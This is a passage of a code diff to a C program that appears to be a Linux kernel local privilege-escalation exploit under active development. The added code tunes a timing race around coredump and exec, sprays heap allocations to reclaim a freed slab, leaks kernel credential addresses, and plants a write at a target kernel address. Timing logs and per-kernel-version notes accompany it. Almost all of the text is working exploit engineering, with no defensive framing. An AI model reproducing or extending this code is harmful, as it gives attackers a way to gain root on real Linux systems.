+                      : (TRIGGER == TRIGGER_KILLABLE ? KILLABLE_GATE_VMAS
+                                                    : GATE_VMAS_DEFAULT);
+    g_gate_spin = g_tuning.gate_spin;
+    g_crash_wait = g_tuning.crash_wait;
+    g_stage_attempts = (int)g_tuning.stage_attempts;
+    g_vma_count = g_tuning.vma_count;
+    g_spray_pre = g_tuning.spray_pre;
+    g_spray_post = g_tuning.spray_post;
+    g_spray_early = g_tuning.spray_early;
+    g_log_on_victim = g_tuning.log_on_victim;
+    if (g_tuning.spray_idle >= 0)
+        g_spray_idle = g_tuning.spray_idle;
+    if (g_tuning.leader_away >= 0)
+        g_leader_away = g_tuning.leader_away;
+    if (g_tuning.kill_dump >= 0)
+        g_kill_dump = g_tuning.kill_dump;
+}
+
+static int tuning_load(const char *path)
+{
+    FILE *f;
+    char *buf;
+    size_t len = 0;
+    struct gl_json_document doc;
+    char err[256];
+    const struct gl_json_value *root, *o;
+    unsigned long long v;
+    int b;
+
+    if (!path || !*path)
+        return 0;
+    f = fopen(path, "rb");
+    if (!f)
+    {
+        logf("[-] tuning: cannot open %s (using defaults)\n", path);
+        return -1;
+    }
+    buf = malloc(64u << 10);
+    if (!buf)
+    {
+        fclose(f);
+        return -1;
+    }
+    while (len < (64u << 10))
+    {
+        size_t n = fread(buf + len, 1, (64u << 10) - len, f);
+
+        if (!n)
+            break;
+        len += n;
+    }
+    fclose(f);
+    if (gl_json_parse(buf, len, &doc, err, sizeof(err)))
+    {
+        logf("[-] tuning: %s (using defaults)\n", err);
+        free(buf);
+        return -1;
+    }
+    root = &doc.root;
+    if ((o = gl_json_get(root, "gate")) && o->type == GL_JSON_OBJECT)
+    {
+        if (!tune_bool(o, "enabled", &b))
+            g_tuning.gate = b;
+        if (!tune_u64(o, "vmas", &v) && v >= 256 && v <= 60000)
+        {
+            g_tuning.gate_vmas = (unsigned)v;
+            g_tuning_gate_vmas_set = 1;
+        }
+        if (!tune_u64(o, "spin", &v) && v <= 100000000ull)
+            g_tuning.gate_spin = (unsigned)v;
+        if (!tune_u64(o, "crash_wait", &v))
+            g_tuning.crash_wait = (unsigned)v;
+    }
+    if ((o = gl_json_get(root, "spray")) && o->type == GL_JSON_OBJECT)
+    {
+        if (!tune_u64(o, "pre", &v) && v <= 1000000ull)
+            g_tuning.spray_pre = (int)v;
+        if (!tune_u64(o, "post", &v) && v <= 1000000ull)
+            g_tuning.spray_post = (int)v;
+        if (!tune_bool(o, "early", &b))
+            g_tuning.spray_early = b;
+        if (!tune_bool(o, "idle", &b))
+            g_tuning.spray_idle = b;
+        if (!tune_bool(o, "log_on_victim", &b))
+            g_tuning.log_on_victim = b;
+    }
+    if (!tune_u64(root, "stage_attempts", &v) && v >= 1 && v <= 64)
+        g_tuning.stage_attempts = (unsigned)v;
+    if (!tune_u64(root, "vma_count", &v) && v >= 256 && v <= 60000)
+        g_tuning.vma_count = (unsigned long)v;
+    if (!tune_bool(root, "leader_away", &b))
+        g_tuning.leader_away = b;
+    if (!tune_bool(root, "kill_dump", &b))
+        g_tuning.kill_dump = b;
+    gl_json_free(&doc);
+    free(buf);
+    logf("[+] tuning %s: gate=%d vmas=%u spin=%u crash_wait=%u attempts=%u "
+         "vma_count=%lu\n",
+         path, g_tuning.gate, g_tuning.gate_vmas, g_tuning.gate_spin,
+         g_tuning.crash_wait, g_tuning.stage_attempts, g_tuning.vma_count);
+    return 0;
+}
+
+static void plant_env_init(void)
+{
+    const char *e;
+
+    /* Compiled trigger defaults, then the internal tuning document (loaded
+     * once at startup by tuning_load), then the diagnostic environment.  The
+     * gate is on for both triggers: on core_state it is the rendezvous, on
+     * killable it is the ordered release's first hold. */
+    g_gate_env = (TRIGGER == TRIGGER_CORE_STATE) ||
+                 (TRIGGER == TRIGGER_KILLABLE);
+    /* The exit-work lever's per-trigger default; the env below overrides. */
+    g_exit_files = (TRIGGER == TRIGGER_KILLABLE) ? KILLABLE_EXIT_FILES
+                                                 : EXIT_FILES_DEFAULT;
+    g_spray_idle = (TRIGGER == TRIGGER_CORE_STATE);
+    g_leader_away = (TRIGGER == TRIGGER_CORE_STATE);
+    g_kill_dump = (TRIGGER == TRIGGER_CORE_STATE);
+    tuning_apply();
+
+    /* TAXONOMY BUILD: 0/0 forces the B-free state (page frees, no spray can
+     * take it), which is what the reap-cost test needs. */
+    if ((e = getenv("TIMER_SPRAY_PRE")))
+        g_spray_pre = atoi(e);
+    if ((e = getenv("TIMER_SPRAY_POST")))
+        g_spray_post = atoi(e);
+    if ((e = getenv("TIMER_SPRAY_EARLY")))
+        g_spray_early = atoi(e);
+    if ((e = getenv("TIMER_LOG_ON_VICTIM")))
+        g_log_on_victim = atoi(e);
+    /* The mmap-lock gate is the default for both triggers (on killable it is
+     * the ordered release's first hold); the env is only an opt-out
+     * (TIMER_GATE=0, A/B and diagnostics). */
+    if ((e = getenv("TIMER_GATE")))
+        g_gate_env = atoi(e) != 0;
+    if ((e = getenv("TIMER_GATE_SPIN")))
+        g_gate_spin = strtoul(e, NULL, 10);
+    if ((e = getenv("TIMER_GATE_WAIT")))
+        g_crash_wait = strtoul(e, NULL, 10);
+    if ((e = getenv("TIMER_GATE_VMAS")))
+    {
+        unsigned long v = strtoul(e, NULL, 10);
+
+        if (v >= 256 && v <= 60000)
+            g_gate_vmas = (unsigned)v;
+    }
+    if ((e = getenv("TIMER_SPRAY_IDLE")))
+        g_spray_idle = atoi(e);
+    if ((e = getenv("TIMER_LEADER_AWAY")))
+        g_leader_away = atoi(e);
+    if ((e = getenv("TIMER_KILL_DUMP")))
+        g_kill_dump = atoi(e);
+    if ((e = getenv("TIMER_STAGE_ATTEMPTS")))
+        g_stage_attempts = atoi(e);
+    if ((e = getenv("TIMER_VMA_COUNT")))
+    {
+        unsigned long v = strtoul(e, NULL, 10);
+
+        if (v >= 256 && v <= 60000)
+            g_vma_count = v;
+    }
+    /* The ordered-release constants are internal and bounded (the plan's B and
+     * the exit-work amount); these overrides exist for the device series and
+     * the checker, not as user-facing knobs. */
+    if ((e = getenv("TIMER_EXIT_FILES")))
+    {
+        int v = atoi(e);
+
+        if (v >= 0 && v <= EXIT_FILES_MAX)
+            g_exit_files = v;
+    }
+    if ((e = getenv("TIMER_ORDER_B_US")))
+    {
+        unsigned long long v = strtoull(e, NULL, 10) * 1000ull;
+
+        if (v <= ORDER_B_MAX_NS)
+            g_order_wait_b_ns = v;
+    }
+    if ((e = getenv("TIMER_ORDER")))
+        g_order_env = atoi(e) != 0;
+    /* The killable gate exists only for the ordered release: TIMER_ORDER=0
+     * is the old-shape control (no gate; the lockers alone). */
+    if (TRIGGER == TRIGGER_KILLABLE)
+    {
+        g_gate_env = g_gate_env && g_order_env;
+        /* The ordered path needs the victim for the exec thread: the leader
+         * (and, in the old shape, the lockers' contention) otherwise shares
+         * it, and a 40 ms scheduling gap after the arm can outrun the first
+         * hold (measured 2026-12-12: t4 131 ms vs h1 108 ms, the leader never
+         * seen blocked).  The away option pins the leader to a locker CPU,
+         * as the core_state ordered release does. */
+        if (g_gate_env)
+            g_leader_away = 1;
+    }
+    if (g_stage_attempts < 1)
+        g_stage_attempts = 1;
+}
+
+/* Log the stage page relative to the gate-in stamp (absolute us when no gate
+ * ran).  The relative unit is microseconds. */
+static void log_plant_stage(int tag, const char *when)
+{
+    unsigned long long t1, t2, t3, t4, t5, cf, cx, tk, now;
+    unsigned long long th1, th2a, th2e, tld, trun, tlgo, ted, h2h;
+    long long r2, r3, r4, r5, rcf, rcx, rk, kd, kz;
+    long long rh1, rh2a, rh2e, rld, rrun, rlgo, red;
+    int krc, kerr;
+
+    if (!g_stage_page)
+        return;
+    t1 = atomic_load(&g_stage_page->t[1]);
+    t2 = atomic_load(&g_stage_page->t[2]);
+    t3 = atomic_load(&g_stage_page->t[3]);
+    t4 = atomic_load(&g_stage_page->t[4]);
+    t5 = atomic_load(&g_stage_page->t[5]);
+    cf = atomic_load(&g_stage_page->t_crash_flag);
+    cx = atomic_load(&g_stage_page->t_crash_fault);
+    tk = atomic_load(&g_stage_page->t_kill);
+    th1 = atomic_load(&g_stage_page->t_h1_end);
+    th2a = atomic_load(&g_stage_page->t_h2_arm);
+    th2e = atomic_load(&g_stage_page->t_h2_end);
+    tld = atomic_load(&g_stage_page->t_leader_d);
+    trun = atomic_load(&g_stage_page->t_leader_run);
+    tlgo = atomic_load(&g_stage_page->t_leader_gone);
+    ted = atomic_load(&g_stage_page->t_exec_d);
+    h2h = atomic_load(&g_stage_page->h2_hold_us);
+    krc = atomic_load(&g_stage_page->kill_ret);
+    kerr = atomic_load(&g_stage_page->kill_errno);
+    now = now_ns();
+    if (t1)
+    {
+        r2 = (long long)(t2 - t1) / 1000;
+        r3 = (long long)(t3 - t1) / 1000;
+        r4 = (long long)(t4 - t1) / 1000;
+        r5 = (long long)(t5 - t1) / 1000;
+        rcf = (long long)(cf - t1) / 1000;
+        rcx = (long long)(cx - t1) / 1000;
+        rk = tk ? (long long)(tk - t1) / 1000 : -1;
+        rh1 = th1 ? (long long)(th1 - t1) / 1000 : -1;
+        rh2a = th2a ? (long long)(th2a - t1) / 1000 : -1;
+        rh2e = th2e ? (long long)(th2e - t1) / 1000 : -1;
+        rld = tld ? (long long)(tld - t1) / 1000 : -1;
+        rrun = trun ? (long long)(trun - t1) / 1000 : -1;
+        rlgo = tlgo ? (long long)(tlgo - t1) / 1000 : -1;
+        red = ted ? (long long)(ted - t1) / 1000 : -1;
+        if (!t2) r2 = -1;
+        if (!t3) r3 = -1;
+        if (!t4) r4 = -1;
+        if (!t5) r5 = -1;
+        if (!cf) rcf = -1;
+        if (!cx) rcx = -1;
+    }
+    else
+    {
+        r2 = t2 ? (long long)(t2 / 1000) : -1;
+        r3 = t3 ? (long long)(t3 / 1000) : -1;
+        r4 = t4 ? (long long)(t4 / 1000) : -1;
+        r5 = t5 ? (long long)(t5 / 1000) : -1;
+        rcf = cf ? (long long)(cf / 1000) : -1;
+        rcx = cx ? (long long)(cx / 1000) : -1;
+        rk = tk ? (long long)(tk / 1000) : -1;
+        rh1 = th1 ? (long long)(th1 / 1000) : -1;
+        rh2a = th2a ? (long long)(th2a / 1000) : -1;
+        rh2e = th2e ? (long long)(th2e / 1000) : -1;
+        rld = tld ? (long long)(tld / 1000) : -1;
+        rrun = trun ? (long long)(trun / 1000) : -1;
+        rlgo = tlgo ? (long long)(tlgo / 1000) : -1;
+        red = ted ? (long long)(ted / 1000) : -1;
+    }
+    /* kd: the killer's latency after the exec entered execve (us).
+     * kz: the parent's observation time minus the kill (us): kill->zombie at
+     * the zombie log, kill->reap at the reap log. */
+    kd = (t4 && tk) ? (long long)(tk - t4) / 1000 : -1;
+    kz = tk ? (long long)(now - tk) / 1000 : -1;
+    if (!tk)
+    {
+        krc = -1;
+        kerr = -1;
+    }
+    else if (krc >= 0)
+        kerr = 0;
+    /* Ordered release (core_state, gate on): h1/h2a/h2e/h2h are the two holds
+     * (h2a is the second hold's request), d/run/gone the parent's observations
+     * of the old main thread (run is where the crash is released), serr the
+     * fail-closed code.  A zero h2e is expected on a working plant: the
+     * crash's zap kills the gate at the second hold's return. */
+    logf("[stage] plant%d %s stage=%u err=%u timeout=%u hold=%lluus vmas=%u "
+         "t1=%lld t2=%lld t3=%lld t4=%lld t5=%lld "
+         "cf=%lld cx=%lld kill=%lld kd=%lld kz=%lld krc=%d kerr=%d "
+         "h1=%lld h2a=%lld h2e=%lld h2h=%llu d=%lld run=%lld gone=%lld "
+         "ed=%lld serr=%u ord=%d files=%d un=%d us(%s)\n",
+         tag, when, atomic_load(&g_stage_page->stage),
+         atomic_load(&g_stage_page->err), atomic_load(&g_stage_page->timeout),
+         atomic_load(&g_stage_page->gate_hold_us),
+         atomic_load(&g_stage_page->gate_vmas),
+         (long long)(t1 ? 0 : -1), r2, r3, r4, r5, rcf, rcx, rk, kd, kz,
+         krc, kerr, rh1, rh2a, rh2e, h2h, rld, rrun, rlgo, red,
+         atomic_load(&g_stage_page->sched_err), g_order,
+         atomic_load(&g_stage_page->prep_nfiles),
+         atomic_load(&g_stage_page->prep_unshared),
+         t1 ? "rel" : "abs");
+    /*
+     * The killable lockers' coverage at the kill.  L<i> is slot i's last
+     * hold: in/out (us, relative to t1) and the hold count; held=1 means the
+     * hold spanned t_kill; gap is t_kill - out when the last hold ended
+     * before the kill.  tg is the old tid's vanish and kg = t_kill - tg is
+     * the killer's own dispatch; t4 -> tg is the exec's window under the
+     * lockers.  The parent reads after the reap, so an in-flight hold shows
+     * as in > out.
+     */
+    {
+        char hb[256];
+        int off = 0;
+        unsigned long long ttg = atomic_load(&g_stage_page->t_tid_gone);
+        long long rtg = ttg ? ((t1 ? (long long)(ttg - t1) : (long long)ttg) /
+                               1000) : -1;
+        long long rkg = (ttg && tk) ? (long long)(tk - ttg) / 1000 : -1;
+
+        hb[0] = 0;
+        for (int i = 0; i < LOCKERS && off < (int)sizeof(hb); i++)
+        {
+            unsigned long long hi = atomic_load(&g_stage_page->hold[i].in);
+            unsigned long long ho = atomic_load(&g_stage_page->hold[i].out);
+            unsigned hn = atomic_load(&g_stage_page->hold[i].n);
+            long long rin = hi ? ((t1 ? (long long)(hi - t1) : (long long)hi) /
+                                  1000) : -1;
+            long long rout = ho ? ((t1 ? (long long)(ho - t1) : (long long)ho) /
+                                   1000) : -1;
+            int held = 0;
+            long long gap = -1;
+
+            if (hi && tk)
+            {
+                held = (hi <= tk) && (ho < hi || ho >= tk);
+                if (!held && ho && ho <= tk)
+                    gap = (long long)(tk - ho) / 1000;
+            }
+            off += snprintf(hb + off, sizeof(hb) - (size_t)off,
+                            "%sL%d=%lld/%lld/%u held=%d gap=%lld",
+                            i ? " " : "", i, rin, rout, hn, held, gap);
+        }
+        logf("[holds] plant%d %s tid_gone=%lld kg=%lld %s\n", tag, when, rtg,
+             rkg, hb);
+    }
+}
+
 static void run_plant(unsigned long long target, int tag, int mode,
                       struct plant_res *res, unsigned char *raw)
 {
@@ -2187,52 +3568,19 @@ static void run_plant(unsigned long long target, int tag, int mode,
     unsigned long long pfn = 0, slab_pfn = 0;
     unsigned char *payload = NULL;
     pthread_t th[SPRAY_THREADS];
+    pthread_t obs_th;
+    struct leader_obs obs;
+    int obs_started = 0;
     struct spray_arg args[SPRAY_THREADS];
     int ready_p[2], ack_p[2], tid_p[2], timer_go[2], arm_p[2];
     long t_arm = -1, t_go = 0;
     memset(res, 0, sizeof(*res));
     memset(&g_tax, 0, sizeof(g_tax)); /* V3B: per-attempt classification */
+    plant_env_init();
+    if (plan_plant_cpus() < 0)
     {
-        /* TAXONOMY BUILD: 0/0 forces the B-free state (page frees, no spray
-         * can take it), which is what the reap-cost test needs. */
-        const char *e = getenv("TIMER_SPRAY_PRE");
-
-        if (e)
-            g_spray_pre = atoi(e);
-        if ((e = getenv("TIMER_SPRAY_POST")))
-            g_spray_post = atoi(e);
-        if ((e = getenv("TIMER_SPRAY_EARLY")))
-            g_spray_early = atoi(e);
-        if ((e = getenv("TIMER_LOG_ON_VICTIM")))
-            g_log_on_victim = atoi(e);
-        if ((e = getenv("TIMER_GATE")))
-            g_gate_env = atoi(e);
-        /* The 5.10 (core_state) scheduling default, 2026-11-21: quiet victim
-         * + no dump.  The killable path keeps its own (sched_yield) schedule
-         * so the 6.1/6.6 behaviour is unchanged.  Env overrides both ways. */
-        if ((e = getenv("TIMER_SPRAY_IDLE")))
-            g_spray_idle = atoi(e);
-        else if (TRIGGER == TRIGGER_CORE_STATE)
-            g_spray_idle = 1;
-        if ((e = getenv("TIMER_LEADER_AWAY")))
-            g_leader_away = atoi(e);
-        else if (TRIGGER == TRIGGER_CORE_STATE)
-            g_leader_away = 1;
-        if ((e = getenv("TIMER_KILL_DUMP")))
-            g_kill_dump = atoi(e);
-        else if (TRIGGER == TRIGGER_CORE_STATE)
-            g_kill_dump = 1;
-        if ((e = getenv("TIMER_STAGE_ATTEMPTS")))
-            g_stage_attempts = atoi(e);
-        if ((e = getenv("TIMER_VMA_COUNT")))
-        {
-            unsigned long v = strtoul(e, NULL, 10);
-
-            if (v >= 256 && v <= 60000)
-                g_vma_count = v;
-        }
-        if (g_stage_attempts < 1)
-            g_stage_attempts = 1;
+        logf("[-] plant%d: layout lost\n", tag);
+        return;
     }
     logf("[+] vma range: %lu VMAs (%lu MB)\n", g_vma_count,
          (g_vma_count * PAGE) >> 20);
@@ -2246,6 +3594,23 @@ static void run_plant(unsigned long long target, int tag, int mode,
         logf("[-] plant%d pipe failed\n", tag);
         return;
     }
+    if (!g_stage_page)
+    {
+        void *sp = mmap(NULL, PAGE, PROT_READ | PROT_WRITE,
+                        MAP_SHARED | MAP_ANONYMOUS, -1, 0);
+
+        if (sp != MAP_FAILED)
+            g_stage_page = sp;
+    }
+    if (g_stage_page)
+        memset(g_stage_page, 0, PAGE);
+    /* The ordered release needs the gate and one shared page (the gate's
+     * second-hold handshake and the parent's observations).  Without either,
+     * the old single-hold shape stays available as the diagnostic control. */
+    g_order = g_gate_env && g_stage_page != NULL && g_order_env;
+    logf("[+] ordered release: %s (B=%lluus exit_files=%d)\n",
+         g_order ? "on (two holds)" : "off (single hold / no gate)",
+         g_order_wait_b_ns / 1000ull, g_exit_files);
     pid_t T = fork();
     if (T < 0)
     {
@@ -2259,6 +3624,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
         close(tid_p[0]);
         close(timer_go[1]);
         close(arm_p[0]);
+        child_restore_signals();
         g_ready_w = ready_p[1];
         g_ack_r = ack_p[0];
         g_tid_w = tid_p[1];
@@ -2295,11 +3661,41 @@ static void run_plant(unsigned long long target, int tag, int mode,
     trace_start();
     if (write(ack_p[1], "A", 1) != 1)
         logf("[-] ack failed\n");
-    struct plant_ids ids = {0, 0, 0};
+    struct plant_ids ids = {0, 0, 0, -1, -1};
     int etid = 0;
     if (read(tid_p[0], &ids, sizeof(ids)) != sizeof(ids))
         logf("[-] exec tid not received\n");
     etid = ids.tid;
+    if (ids.cpu < 0)
+    {
+        kill(T, SIGKILL);
+        waitpid(T, NULL, 0);
+        layout_fail("[-] layout: plant%d exec did not report its cpu\n", tag);
+    }
+    if (ids.cpu != g_cpus.victim)
+    {
+        kill(T, SIGKILL);
+        waitpid(T, NULL, 0);
+        layout_fail("[-] layout: plant%d exec landed cpu%d, victim cpu%d\n",
+                    tag, ids.cpu, g_cpus.victim);
+    }
+    if (TRIGGER == TRIGGER_CORE_STATE && ids.crasher_cpu >= 0)
+    {
+        if (g_gate_env && ids.crasher_cpu == g_cpus.victim)
+        {
+            kill(T, SIGKILL);
+            waitpid(T, NULL, 0);
+            layout_fail("[-] layout: plant%d crasher on the victim under "
+                        "the gate\n", tag);
+        }
+        if (!g_gate_env && ids.crasher_cpu != g_cpus.victim)
+        {
+            kill(T, SIGKILL);
+            waitpid(T, NULL, 0);
+            layout_fail("[-] layout: plant%d crasher landed cpu%d, victim "
+                        "cpu%d\n", tag, ids.crasher_cpu, g_cpus.victim);
+        }
+    }
     /* The exec thread passes the helper pids over the tid pipe; the sentinel
      * is the only mm user whose SIGKILL is set by the coredump's zap (and by
      * nothing else), so its pending bit marks the zap.  Poll it and kill the
@@ -2325,7 +3721,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
      * the slab pfn and the linear-map base now, before the exec/free, so the
      * spray is already running when the victim slab returns to the buddy.
      */
-    long n = read_cpu(g_cpus.victim, raw, 48u << 20);
+    long n = read_cpu(ids.cpu, raw, 48u << 20);
     unsigned long long kept[NTIMERS];
     unsigned long long V = 0, site0 = 0;
     unsigned long long vslab;
@@ -2564,6 +3960,40 @@ static void run_plant(unsigned long long target, int tag, int mode,
         }
     }
     /*
+     * Start the two process-table observations before the release: 'D' arms
+     * the gate's second hold, the comm change records the pid exchange.
+     * Failure to start is not fatal; the gate fails closed without the arm.
+     */
+    if (g_order)
+    {
+        obs.target = (int)T;
+        obs.crasher = ids.crasher;
+        atomic_store(&g_obs_stop, 0);
+        if (!pthread_create(&obs_th, NULL, leader_observer, &obs))
+            obs_started = 1;
+        else
+            logf("[!] plant%d leader observer failed; the gate will stay at "
+                 "one hold\n", tag);
+        /* The exit-work lever must be in place before the release.  On
+         * killable it widens exit_mm's read release -> the leader's exit, so
+         * the second hold's grant happens before the exec's read (a queued
+         * writer alone does not block the read's fast path; a *granted* one
+         * does). */
+        {
+            unsigned long long t0 = now_ns();
+
+            while (!atomic_load(&g_stage_page->prep_done))
+            {
+                if (now_ns() - t0 > 2000000000ull)
+                {
+                    logf("[!] plant%d exit lever prep timeout\n", tag);
+                    break;
+                }
+                usleep(200);
+            }
+        }
+    }
+    /*
      * Release the race without spray CPU contention; V is already captured,
      * so the burst can start immediately after the zombie appears.
      */
@@ -2607,6 +4037,11 @@ static void run_plant(unsigned long long target, int tag, int mode,
     unlink("core"); /* a stale dump from an earlier attempt */
     if (wait_zombie(T, &si))
     {
+        if (obs_started)
+        {
+            atomic_store(&g_obs_stop, 1);
+            pthread_join(obs_th, NULL);
+        }
         atomic_store(&g_burst, 1); /* TAXONOMY BUILD: unblock the sprayers */
         atomic_store(&g_stop_spray, 1);
         atomic_store(&g_burst2, 1);
@@ -2619,8 +4054,14 @@ static void run_plant(unsigned long long target, int tag, int mode,
         g_held++;
         return;
     }
+    if (obs_started)
+    {
+        atomic_store(&g_obs_stop, 1);
+        pthread_join(obs_th, NULL);
+    }
     logf("[+] plant%d target=%d etid=%d zombie code=%d status=%d\n",
          tag, T, etid, si.si_code, si.si_status);
+    log_plant_stage(tag, "zombie");
     if (t_arm >= 0)
         logf("[+] plant%d arm->zombie %ld ms\n", tag, now_ms() - t_arm);
     if (g_dump_kill_seen >= 0)
@@ -2650,11 +4091,16 @@ static void run_plant(unsigned long long target, int tag, int mode,
         {
             int st = 0;
 
-            /* execve succeeded: no stale node, safe to reap and retry. */
+            /* execve succeeded: no stale node, safe to reap and retry.  The
+             * crash was never released (the gate failed closed, or the crash
+             * lost the line); stop the crasher rather than let it spin out its
+             * wait on the old mm. */
+            if (g_order && ids.crasher > 0)
+                (void)kill(ids.crasher, SIGKILL);
             waitpid(T, &st, 0);
             logf("[-] plant%d exec succeeded (status=%d); retryable\n",
                  tag, si.si_status);
-            res->retry = 1;
+                res->retry = 1;
             free(payload);
             return;
         }
@@ -2796,6 +4242,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     if (getenv("TIMER_TRACE_KEEP"))
         wr(TR "/tracing_on", "0"); /* freeze the reap's probe records */
     logf("[+] plant%d reaped status=%#x\n", tag, st);
+    log_plant_stage(tag, "reap");
     res->A = V + g_timer_node_off;
     res->ok = 1;
     logf("[+] plant%d write mode=%s target=%#llx\n", tag,
@@ -2819,7 +4266,9 @@ static unsigned long long leak_cred(unsigned char *raw,
         int go[2], st[2];
         pid_t p;
         long n;
-        int c = 0, hello = 0, tc = 0;
+        int c = 0, tc = 0;
+        struct child_hello hello;
+        int hello_ok = 0;
         unsigned long long R = 0, site = 0, task = 0;
 
         if (pipe(go) || pipe(st))
@@ -2855,12 +4304,15 @@ static unsigned long long leak_cred(unsigned char *raw,
                 logf("[wake] spin page unavailable; pipe wake\n");
         }
         trace_start();
+        if (plan_leak_cpus() < 0)
+            logf("[-] leak: layout lost\n");
         p = fork();
         if (p == 0)
         {
             int g2, s2;
             char ch;
 
+            child_restore_signals();
             close(go[1]);
             close(st[0]);
             g2 = fcntl(go[0], F_DUPFD, 20);
@@ -2873,7 +4325,21 @@ static unsigned long long leak_cred(unsigned char *raw,
             close(g2);
             dup2(s2, 4);
             close(s2);
-            pin_role(g_cpus.victim, "leak child");
+            {
+                int leak_list[CPU_ALLOC_MAX_CPUS];
+                int n_leak = mask_list(
+                    pinning_mask(&g_layout, pinning_find(&g_layout, "leak")),
+                    leak_list, CPU_ALLOC_MAX_CPUS);
+                int lc = pin_mask(leak_list, n_leak, "leak child");
+
+                if (lc < 0)
+                {
+                    struct child_hello bad = {CHILD_HELLO, -1, 0};
+
+                    (void)write(4, &bad, sizeof(bad));
+                    _exit(125);
+                }
+            }
             if (read(3, &ch, 1) != 1)
                 _exit(126);
             {
@@ -2920,20 +4386,37 @@ static unsigned long long leak_cred(unsigned char *raw,
         usleep(50000);
         trace_stop();
         /*
-         * The fork's task_struct allocation ran in this (logger) process
-         * before the fork; the child's exec cred allocation ran on the
-         * victim CPU.  Concatenate both buffers -- the scans filter by pid.
+         * The child reports the CPU its exec ran on before it re-pins to the
+         * wake CPU.  Read *that* CPU's buffer (the exec cred allocation), not
+         * the planned victim: the allocator's mask may have landed elsewhere.
+         * The parent's own fork/task allocation is on the logger's actual CPU.
          */
-        n = read_cpu(g_cpus.log, raw,
-                     (g_cpus.victim != g_cpus.log ? 24u : 48u) << 20);
-        if (g_cpus.victim != g_cpus.log)
+        memset(&hello, 0, sizeof(hello));
         {
-            size_t off = n > 0 ? (size_t)n : 0;
-            long n2 = read_cpu(g_cpus.victim, raw + off,
-                               (48u << 20) - off);
+            struct pollfd hf = {.fd = st[0], .events = POLLIN};
 
-            if (n2 > 0)
-                n += n2;
+            if (poll(&hf, 1, 1000) > 0 &&
+                read(st[0], &hello, sizeof(hello)) == sizeof(hello) &&
+                hello.magic == CHILD_HELLO)
+                hello_ok = 1;
+        }
+        if (hello_ok && !hello.ok)
+            layout_fail("[-] layout: the leak child could not take any "
+                        "leak-mask cpu\n");
+        {
+            int pcpu = sched_getcpu();
+            int ccpu = hello_ok ? hello.cpu : g_cpus.victim;
+
+            n = read_cpu(pcpu, raw,
+                         (ccpu != pcpu ? 24u : 48u) << 20);
+            if (ccpu != pcpu)
+            {
+                size_t off = n > 0 ? (size_t)n : 0;
+                long n2 = read_cpu(ccpu, raw + off, (48u << 20) - off);
+
+                if (n2 > 0)
+                    n += n2;
+            }
         }
         if (n > 0)
         {
@@ -2942,17 +4425,13 @@ static unsigned long long leak_cred(unsigned char *raw,
             if (getenv("TIMER_DIAG_TASK"))
                 diag_task_scan(raw, (size_t)n, getpid());
         }
-        if (R && (!g_fake_stage || task))
+        if (R && (!g_fake_stage || task) && hello_ok)
         {
-            struct pollfd pf = {.fd = st[0], .events = POLLIN};
-
-            if (poll(&pf, 1, 2000) > 0 &&
-                read(st[0], &hello, sizeof(hello)) == sizeof(hello) &&
-                hello == CHILD_HELLO)
             {
                 logf("[cred] attempt=%d child=%d R=%#llx site_low=%#llx "
-                     "recs=%d task=%#llx task_recs=%d\n",
-                     attempt, p, R, site & 0x1fffff, c, task, tc);
+                     "recs=%d task=%#llx task_recs=%d ecpu=%d\n",
+                     attempt, p, R, site & 0x1fffff, c, task, tc,
+                     hello.cpu);
                 if (wake)
                 {
                     int ready = 0;
@@ -2978,9 +4457,9 @@ static unsigned long long leak_cred(unsigned char *raw,
                 return R;
             }
         }
-        logf("[cred] attempt=%d child=%d R=%#llx hello=%#x recs=%d "
+        logf("[cred] attempt=%d child=%d R=%#llx hello=%d ecpu=%d recs=%d "
              "task=%#llx task_recs=%d failed\n",
-             attempt, p, R, hello, c, task, tc);
+             attempt, p, R, hello_ok, hello.cpu, c, task, tc);
         if (wake)
             munmap((void *)wake, 4096);
         if (wfd >= 0)
@@ -2997,7 +4476,8 @@ static int wait_child_main(const char *mode, int wake_fd)
 {
     struct child_report rep;
     char ch;
-    int hello = CHILD_HELLO;
+    struct child_hello hello;
+    int exec_cpu = sched_getcpu();
     volatile unsigned *wake = NULL;
 
     /* The leak child was pinned to the victim CPU for the exec's cred
@@ -3024,8 +4504,12 @@ static int wait_child_main(const char *mode, int wake_fd)
             }
         }
     }
-    /* The affinity was set before execve (pin_role in leak_cred) and execve
-     * preserves it; this process never derives the layout. */
+    /* The affinity was set before execve (the leak mask in leak_cred) and
+     * execve preserves it; this process never derives the layout.  The exec
+     * CPU is sampled at entry, before the wake re-pin below. */
+    hello.magic = CHILD_HELLO;
+    hello.cpu = exec_cpu;
+    hello.ok = 1;
     if (write(4, &hello, sizeof(hello)) != sizeof(hello))
         _exit(130);
     if (wake)
@@ -3382,6 +4866,7 @@ int main(int argc, char **argv)
     int have_profile = 0;
     int argi = 1;
     const char *profile_path = NULL;
+    const char *tuning_path = NULL;
     const char *vr_tag_clear = NULL;
     const char *mode;
 
@@ -3401,6 +4886,18 @@ int main(int argc, char **argv)
         if (!strncmp(argv[argi], "--profile=", 10))
         {
             profile_path = argv[argi] + 10;
+            argi++;
+            continue;
+        }
+        if (!strcmp(argv[argi], "--tuning") && argi + 1 < argc)
+        {
+            tuning_path = argv[argi + 1];
+            argi += 2;
+            continue;
+        }
+        if (!strncmp(argv[argi], "--tuning=", 9))
+        {
+            tuning_path = argv[argi] + 9;
             argi++;
             continue;
         }
@@ -3430,6 +4927,13 @@ int main(int argc, char **argv)
         vr_tag_clear = getenv("GHOSTLOCK_VRKO_TAG_CLEAR");
     g_vrko_mode = vrko_mode_parse(vr_tag_clear);
     mode = argi < argc ? argv[argi] : "";
+    /* This process becomes the parked holder after a hit; protect its
+     * lifetime before anything is planted (a startup-time action, outside
+     * the copy/walk window).  `wait` is this binary re-exec'd as the leak
+     * child (it execs /proc/self/exe ... wait): it is not the holder, and it
+     * must keep the default signal dispositions for the handoff worker. */
+    if (strcmp(mode, "wait"))
+        holder_protect();
     {
         const char *sw = getenv("TIMER_SPIN_WAKE");
 
@@ -3502,6 +5006,8 @@ int main(int argc, char **argv)
         return 0;
     }
     logf("[+] build %s\n", release);
+    if (tuning_path)
+        tuning_load(tuning_path);
 
     if (!strcmp(mode, "wait"))
         return wait_child_main(argi + 1 < argc ? argv[argi + 1] : "verify",
@@ -3546,7 +5052,11 @@ int main(int argc, char **argv)
         }
     }
 
-    derive_cpus();
+    if (derive_cpus() != 0)
+    {
+        logf("[-] layout: no allocatable layout\n");
+        return 4;
+    }
